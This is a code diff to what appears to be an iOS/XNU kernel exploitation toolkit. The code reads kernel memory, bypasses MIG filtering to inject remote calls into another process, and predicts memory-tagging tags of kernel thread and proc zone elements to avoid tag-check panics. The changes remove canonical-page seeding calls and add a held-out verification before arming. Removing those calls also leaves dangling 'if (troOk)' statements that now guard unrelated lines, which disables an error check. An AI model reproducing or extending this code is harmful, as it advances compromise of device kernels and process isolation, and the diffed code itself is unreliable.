@@ -3529,7 +3529,6 @@ static RcSyntheticThreadState rc_thread_owner_state(uint64_t thread, uint64_t ta
     uint64_t tro = 0, owner = 0;
     if (early_kread_checked(thread + off_thread_t_tro, &tro, sizeof(tro))) {
         tro = rc_tro_tagged_from_raw(tro);
-        kread_note_ro_object(rc_canonical_from_raw44(tro));  // seed canonical page; deref tagged
         if (!is_kaddr_valid(tro)) {
             result = RC_SYNTH_GONE;
         } else {
@@ -4684,7 +4683,9 @@ static uint64_t rc_canonical_from_raw44(uint64_t v) {
 // (tasks fe->f9 across boots; latest device FAR expected tag
 // 0xf0), so guessing 0x5 converts a soft failure into a kernel
 // tag-check panic. The canonical page is separately seeded via
-// kread_note_ro_object at the call sites for the gate.
+// (tro pages are NEVER seeded: tagged zone; seeding grants untagged
+// canonical reads to a tagged page -- latent panic mis-grant, removed
+// 2026-12-29 audit #4. Canonical tro reads refuse->0, derefs use tagged form.)
 // ---- tro-tag via zone IRG model (24A446) ----
 // zone_page_init (fe000ad6c604) tags every threads_ro element at
 // page-init: tag = IRG(elemVA, seed), seed = 0xd555 when
@@ -4915,13 +4916,43 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             if (nPlain > 0 && matchCnt[form][rule] == nPlain) {
                 nMatch++; bestForm = form; bestRule = rule;
             }
+    // Held-out verification (audit-stability #2): predict the tag of
+    // a proc element NOT used in fitting (kernproc's le_next
+    // neighbour). Pure computation over one extra qword read of the
+    // same class as sample[1]. A single-sample unanimous fit matches
+    // by chance ~27% of the time (6 combos x 1/15) -- never arm on
+    // that alone: require nPlain>=2 unanimous, or a held-out hit.
+    int heldMatch = 0, heldAvail = 0;
+    uint64_t heldRaw = 0;
+    uint8_t heldWant = 0, heldPred = 0xff;
+    if (nMatch == 1 && kernCanon && is_kaddr_valid(kernCanon)) {
+        heldRaw = kread64(kernCanon + off_proc_p_list_le_next);
+        uint64_t heldElem = heldRaw ? rc_canonical_from_raw44(heldRaw) : 0;
+        uint8_t htop = (uint8_t)(heldRaw >> 56);
+        heldWant = (uint8_t)(htop & 0xfULL);
+        uint64_t heldPA = 0;
+        if (heldElem && heldElem != samples[1].elemCanon &&
+            htop >= 0xf0 && htop <= 0xfe && heldWant != 0 &&
+            rc_pa_for_canon(heldElem, &heldPA) &&
+            rc_irg_tag_at(bestForm, bestRule, heldElem, heldPA,
+                          krw_proc_zone_elemsize, krw_proc_zone_hdr,
+                          krw_proc_zone_epp, &heldPred)) {
+            heldAvail = 1;
+            heldMatch = (heldPred == heldWant);
+        }
+    }
     mo += snprintf(mega + mo, sizeof(mega) - mo, " unanimous=%d", nMatch);
+    mo += snprintf(mega + mo, sizeof(mega) - mo,
+                   " heldRaw=%#llx heldWant=%u heldPred=%u held=%d/%d",
+                   (unsigned long long)heldRaw, heldWant, heldPred,
+                   heldMatch, heldAvail);
     printf("%s\n", mega);
     fflush(stdout);
 
-    if (!havePA || nMatch != 1) {
-        printf("[RC] tro tag learn: NOT arming (havePA=%d unanimous=%d); fail-closed\n",
-               (int)havePA, nMatch);
+    bool confirm = (nPlain >= 2) || (heldAvail && heldMatch);
+    if (!havePA || nMatch != 1 || !confirm) {
+        printf("[RC] tro tag learn: NOT arming (havePA=%d unanimous=%d confirm=%d nPlain=%d held=%d/%d); fail-closed\n",
+               (int)havePA, nMatch, (int)confirm, nPlain, heldMatch, heldAvail);
         fflush(stdout);
         return 0;
     }
@@ -4952,7 +4983,6 @@ static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
     thread = rc_retag_thread_entry(thread);
     if (!thread || (((thread >> 56) & 0xffULL) == 0xffULL)) return false;
     uint64_t tro = rc_tro_tagged_from_raw(kread64(thread + off_thread_t_tro));
-    kread_note_ro_object(rc_canonical_from_raw44(tro));  // seed canonical page; deref tagged
     if (!tro || !is_kaddr_valid(tro)) return false;
     uint64_t ttask = kread64(tro + off_thread_ro_tro_task);
     return ttask && rc_plain_kernel_ptr(ttask) == rc_plain_kernel_ptr(task);
@@ -5852,7 +5882,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     uint64_t dummyThreadTro = rc_tro_tagged_from_raw(dummyTroRaw);
     bool troOk = is_kaddr_valid(dummyThreadTro);
     if (troOk)
-        kread_note_ro_object(rc_canonical_from_raw44(dummyThreadTro));  // seed canonical page; derefs use tagged form
     RC_DEBUG("[%s:%d] dummyThreadTro=%#llx\n",
              __FUNCTION__, __LINE__, dummyThreadTro);
     {   // t_tro discriminator: XNU main tally (machine@248+264, then
@@ -5874,7 +5903,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             for (int ci = 0; ci < 6; ci++) {
                 uint64_t tro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + cands[ci]));
                 if (!is_kaddr_valid(tro)) continue;
-                kread_note_ro_object(rc_canonical_from_raw44(tro));
                 uint64_t back = rc_plain_kernel_ptr(kread64(tro + off_thread_ro_tro_task));
                 if (troProbeLogs++ < 12) {
                     printf("[RC] t_tro probe off=0x%x tro=%#llx tro_task=%#llx want=%#llx match=%d\n",
@@ -5898,7 +5926,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     dummyThreadTro = rc_tro_tagged_from_raw(kread64(dummyThreadAddr + off_thread_t_tro));
     troOk = is_kaddr_valid(dummyThreadTro);
     if (troOk)
-        kread_note_ro_object(rc_canonical_from_raw44(dummyThreadTro));
     if (!troOk) {
         printf("[%s:%d] dummy thread tro invalid %#llx\n",
                __FUNCTION__, __LINE__, dummyThreadTro);
@@ -6797,7 +6824,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         g_RC_dummyThreadMach = pthread_mach_thread_np(dummyThread);
         g_RC_dummyThreadAddr = task_get_ipc_port_kobject(selfTask, g_RC_dummyThreadMach);
         g_RC_dummyThreadTro  = rc_tro_tagged_from_raw(kread64(g_RC_dummyThreadAddr + off_thread_t_tro));
-        kread_note_ro_object(rc_canonical_from_raw44(g_RC_dummyThreadTro));
         sleep(1);
         if (!set_exception_port_on_thread(secondExceptionPort, g_RC_callThreadAddr, useMigFilterBypass)) {
             if(useMigFilterBypass)
